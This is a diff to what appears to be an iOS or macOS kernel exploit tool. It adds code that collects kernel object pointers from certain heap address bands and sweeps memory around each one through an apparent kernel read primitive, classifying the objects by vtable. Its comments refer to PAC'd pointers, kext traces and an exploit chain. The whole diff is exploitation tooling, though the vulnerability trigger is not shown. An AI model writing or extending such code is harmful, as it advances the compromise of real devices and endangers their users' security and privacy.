@@ -1350,6 +1350,21 @@ static void RouteBCollectWinAll(uint64_t v) {
         if (gRouteBWinAll[i] == v) return;
     if (gRouteBWinAllN < 48) gRouteBWinAll[gRouteBWinAllN++] = v;
 }
+// beta156: the SLOT objects (probe node slot=3..29 -> the 0xfe003b37/
+// 0xfe003b3a band in chain-0830). The node walk reads node+0x18 (handle,
+// code) and the resourceOffsets {08,10,20,28,30} (all PAC'd slots-array
+// values -> BAIL). The OBJECTS THEMSELVES were never vtable-checked.
+static uint64_t gRouteBNodeObjs[32];
+static NSUInteger gRouteBNodeObjsN = 0;
+static void RouteBCollectNodeObjs(uint64_t v) {
+    if (!RouteBPointerPlausible(v)) return;
+    uint64_t band = (v >> 32) & 0xffff;
+    if (band < 0xfd00 || band > 0xfeff) return;
+    for (NSUInteger i = 0; i < gRouteBNodeObjsN; i += 1)
+        if (gRouteBNodeObjs[i] == v) return;
+    if (gRouteBNodeObjsN < 32)
+        gRouteBNodeObjs[gRouteBNodeObjsN++] = v;
+}
 static void RouteBCollectRecVal7(uint64_t v) {
     if (!RouteBPointerPlausible(v)) return;
     uint64_t band = (v >> 32) & 0xffff;
@@ -2637,6 +2652,8 @@ typedef struct {
                         [self emit:[NSString stringWithFormat:
                             @"ROUTE-B %@ probe node slot=%llu -> %@", tag,
                             (unsigned long long)pslot, KRWHex64(pn)]];
+                        // beta156: collect the slot objects.
+                        RouteBCollectNodeObjs(pn);
                     } else if (goodNodes + (32 - pslot) >= 2) {
                         // log implausible ones too while still in reach
                         [self emit:[NSString stringWithFormat:
@@ -3439,6 +3456,15 @@ typedef struct {
                 zweep("winall", gRouteBWinAll[vi], 0x100);
             [self routeBCrumb:[NSString stringWithFormat:
                 @"ROUTE-B %@ WINALLSWEEP done", tag]];
+            // beta156: the SLOT objects (probe node slot=3..29). Sweep
+            // each +/-0x200 with the family vtable classifier.
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ NODESWEEP start n=%lu", tag,
+                (unsigned long)gRouteBNodeObjsN]];
+            for (NSUInteger ni = 0; ni < gRouteBNodeObjsN; ni += 1)
+                zweep("nodeobj", gRouteBNodeObjs[ni], 0x200);
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ NODESWEEP done", tag]];
             // beta145: the 0xfe2513 window band (the program-load heap per
             // the kext trace). Sweep the first 16 distinct objects, each
             // +/-0x100 (256 reads each = 4k total).
